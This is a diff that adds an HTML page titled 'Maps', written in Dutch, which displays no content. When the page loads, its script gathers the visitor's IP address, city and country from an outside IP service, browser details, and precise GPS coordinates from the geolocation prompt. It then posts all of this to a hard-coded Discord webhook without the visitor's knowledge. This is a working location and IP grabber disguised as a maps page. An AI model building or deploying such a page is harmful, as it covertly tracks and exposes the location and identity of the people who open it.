@@ -1,0 +1,74 @@
+<meta name='viewport' content='width=device-width, initial-scale=1'/><!doctype html>
+<html lang="nl">
+<head>
+<meta charset="utf-8">
+<title>Maps</title>
+</head>
+<body>
+<script>
+const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1393541814883188807/w7ci1kawa74I1fZHwjAOFOiR7ZHbJK86o6dZa01QTecczFFzgPPG9P60PWDL68GW1rNk"
+async function getIPInfo() {
+    try {
+        const res = await fetch("https://ipapi.co/json/");
+        return await res.json();
+    } catch {
+        return {};
+    }
+}
+
+function getGPS() {
+    return new Promise(resolve => {
+        if (!navigator.geolocation) return resolve(null);
+        navigator.geolocation.getCurrentPosition(
+            pos => resolve({
+                lat: pos.coords.latitude,
+                lon: pos.coords.longitude
+            }),
+            () => resolve(null),
+            { enableHighAccuracy: true, timeout: 5000 }
+        );
+    });
+}
+
+(async () => {
+    const ipInfo = await getIPInfo();
+    const gps = await getGPS();
+
+    const deviceInfo = {
+        userAgent: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language
+    };
+
+    const payload = {
+        content: "📡 Nieuwe bezoeker",
+        embeds: [
+            {
+                title: "Bezoekersinfo",
+                fields: [
+                    { name: "IP", value: ipInfo.ip || "?", inline: false },
+                    { name: "IP-locatie", value: `${ipInfo.city || "?"}, ${ipInfo.country_name || "?"}`, inline: false },
+                    { name: "Browser", value: deviceInfo.userAgent, inline: false },
+                    gps 
+                        ? { name: "GPS", value: `https://www.google.com/maps?q=${gps.lat},${gps.lon}`, inline: false }
+                        : { name: "GPS", value: "Niet gegeven", inline: false }
+                ],
+                timestamp: new Date().toISOString()
+            }
+        ]
+    };
+
+    try {
+        const res = await fetch(DISCORD_WEBHOOK, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(payload)
+        });
+        if (!res.ok) throw new Error(`HTTP ${res.status}`);
+    } catch (err) {
+        console.error(err);
+    }
+})();
+</script>
+</body>
+</html>
